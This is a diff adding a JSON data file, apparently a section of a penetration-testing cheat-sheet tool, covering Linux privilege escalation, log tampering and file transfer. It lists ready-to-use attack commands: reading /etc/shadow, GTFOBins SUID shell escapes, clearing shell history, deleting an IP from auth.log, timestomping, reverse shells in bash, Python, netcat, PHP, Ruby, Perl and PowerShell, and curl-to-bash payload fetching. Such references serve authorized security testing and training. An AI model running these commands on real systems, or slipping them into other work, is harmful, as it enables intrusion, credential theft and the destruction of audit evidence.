@@ -1,0 +1,76 @@
+{
+  "id": "privesc-shells",
+  "label": "05 · PrivEsc, Shells & Transfer",
+  "group": "pentest",
+  "summary": "Linux privilege escalation checks, GTFOBins SUID abuse, log stealth, reverse shells, TTY upgrade, and file transfers.",
+  "sections": [
+    {
+      "title": "Linux Privilege Escalation",
+      "commands": [
+        { "cmd": "id", "desc": "Current user and groups" },
+        { "cmd": "sudo -l", "desc": "List sudo privileges" },
+        { "cmd": "cat /etc/passwd", "desc": "List all users" },
+        { "cmd": "cat /etc/shadow", "desc": "Password hashes (if readable)" },
+        { "cmd": "cat ~/.bash_history", "desc": "User bash command history" },
+        { "cmd": "find / -perm -4000 -type f 2>/dev/null", "desc": "Find SUID binaries" },
+        { "cmd": "find / -perm -2000 -type f 2>/dev/null", "desc": "Find SGID binaries" },
+        { "cmd": "find / -writable -type f 2>/dev/null | grep -v proc", "desc": "Find writable files" },
+        { "cmd": "find / -writable -type d 2>/dev/null", "desc": "Find writable directories" },
+        { "cmd": "crontab -l && cat /etc/crontab && ls -la /etc/cron*", "desc": "Inspect cron jobs" },
+        { "cmd": "ps aux && ss -tlnp", "desc": "Running processes & internal listening ports" },
+        { "cmd": "uname -a && cat /etc/os-release && cat /proc/version", "desc": "Kernel & OS version info" },
+        { "cmd": "getcap -r / 2>/dev/null", "desc": "Find binaries with Linux capabilities" },
+        { "cmd": "wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh && chmod +x linpeas.sh && ./linpeas.sh", "desc": "Download and run LinPEAS" },
+        { "cmd": "find . -exec /bin/sh -p \\; -quit", "desc": "GTFOBins SUID find abuse" },
+        { "cmd": "vim -c ':!/bin/sh'", "desc": "GTFOBins SUID vim abuse" },
+        { "cmd": "python -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'", "desc": "GTFOBins SUID python abuse" }
+      ]
+    },
+    {
+      "title": "Log Hygiene & Timestomping",
+      "commands": [
+        { "cmd": "history -c && history -w && cat /dev/null > ~/.bash_history", "desc": "Clear bash history" },
+        { "cmd": "export HISTFILE=/dev/null && bash --noprofile --norc", "desc": "Run shell without recording history" },
+        { "cmd": "grep -v \"your_ip\" /var/log/auth.log > /tmp/auth.log && mv /tmp/auth.log /var/log/auth.log", "desc": "Filter specific IP from auth.log" },
+        { "cmd": "touch -t 202001010000.00 file", "desc": "Timestomp file to Jan 1, 2020" },
+        { "cmd": "touch -r reference_file target_file", "desc": "Match timestamp of reference file" }
+      ]
+    },
+    {
+      "title": "Reverse Shells & TTY Upgrade",
+      "commands": [
+        { "cmd": "nc -lvnp PORT", "desc": "Basic Netcat listener" },
+        { "cmd": "rlwrap nc -lvnp PORT", "desc": "Netcat listener with arrow-key readline history" },
+        { "cmd": "bash -i >& /dev/tcp/IP/PORT 0>&1", "desc": "Bash interactive TCP reverse shell" },
+        { "cmd": "bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'", "desc": "Bash TCP reverse shell (subshell)" },
+        { "cmd": "python3 -c 'import os,pty,socket;s=socket.socket();s.connect((\"IP\",PORT));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/bash\")'", "desc": "Python 3 PTY reverse shell" },
+        { "cmd": "nc -e /bin/bash IP PORT", "desc": "Netcat reverse shell (-e)" },
+        { "cmd": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc IP PORT >/tmp/f", "desc": "Netcat mkfifo reverse shell (OpenBSD nc)" },
+        { "cmd": "php -r '$sock=fsockopen(\"IP\",PORT);exec(\"sh <&3 >&3 2>&3\");'", "desc": "PHP reverse shell" },
+        { "cmd": "ruby -rsocket -e 'f=TCPSocket.open(\"IP\",PORT).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'", "desc": "Ruby reverse shell" }
+      ],
+      "snippets": [
+        {
+          "title": "Perl, PowerShell Reverse Shells & TTY Upgrade",
+          "lang": "bash",
+          "code": "# Perl\nperl -e 'use Socket;$i=\"IP\";$p=PORT;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"sh -i\");'\n\n# PowerShell (Windows)\npowershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('IP',PORT);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"\n\n# Upgrade Shell to Fully Interactive TTY\npython3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n# Press Ctrl+Z\nstty raw -echo; fg\nexport TERM=xterm\nstty rows 40 cols 150"
+        }
+      ]
+    },
+    {
+      "title": "File Transfer Methods",
+      "commands": [
+        { "cmd": "python3 -m http.server 8080", "desc": "HTTP server in current directory" },
+        { "cmd": "wget http://IP:8080/file", "desc": "Download file with wget" },
+        { "cmd": "curl http://IP:8080/file -o file", "desc": "Download file with curl" },
+        { "cmd": "curl http://IP:8080/file | bash", "desc": "Download and execute script in memory" },
+        { "cmd": "nc -lvp 4444 > received_file", "desc": "Netcat receive file (sender: nc IP 4444 < file)" },
+        { "cmd": "scp -i key.pem file user@IP:/destination", "desc": "Transfer file via SCP" },
+        { "cmd": "base64 file > file.b64", "desc": "Encode file to base64 (decode: base64 -d file.b64 > file)" },
+        { "cmd": "certutil -urlcache -split -f http://IP/file output", "desc": "Download on Windows target via certutil" },
+        { "cmd": "impacket-smbserver share . -smb2support", "desc": "Start SMB share (Windows: copy \\\\IP\\share\\file .)" },
+        { "cmd": "socat TCP4-LISTEN:4444,fork file:file", "desc": "Socat file server (client: socat TCP4:IP:4444 file:out,create)" }
+      ]
+    }
+  ]
+}
